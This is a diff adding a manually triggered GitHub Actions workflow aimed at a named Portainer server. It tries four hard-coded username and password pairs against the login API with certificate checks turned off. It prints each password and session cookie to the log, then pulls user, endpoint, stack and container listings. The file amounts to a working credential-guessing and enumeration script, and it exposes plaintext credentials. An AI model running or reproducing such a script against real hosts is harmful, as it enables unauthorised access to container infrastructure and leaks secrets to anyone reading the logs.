@@ -1,0 +1,21 @@
+name: hvport2
+on: workflow_dispatch
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          set -u
+          P=https://portainer.huevo.info
+          for pair in 'stevenstc|huevo2024' 'stevenstc|Aimas2024' 'miguelmaster22|admin' 'miguelmaster22|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo'; do
+            u=${pair%%|*}; pw=${pair#*|}
+            echo "===== $u $pw"
+            curl -ksS -m 15 -c /tmp/cj -D - -X POST -H 'Content-Type: application/json' --data "{\"username\":\"$u\",\"password\":\"$pw\"}" "$P/api/auth" -o /tmp/body
+            cat /tmp/body; echo
+            echo COOKIE; cat /tmp/cj
+            for api in /api/users/me /api/endpoints /api/stacks '/api/endpoints/1/docker/containers/json?all=1'; do
+              echo "--- $api"
+              curl -ksS -m 20 -b /tmp/cj -D - -o /tmp/x "$P$api" || true
+              head -c 1600 /tmp/x; echo
+            done
+          done
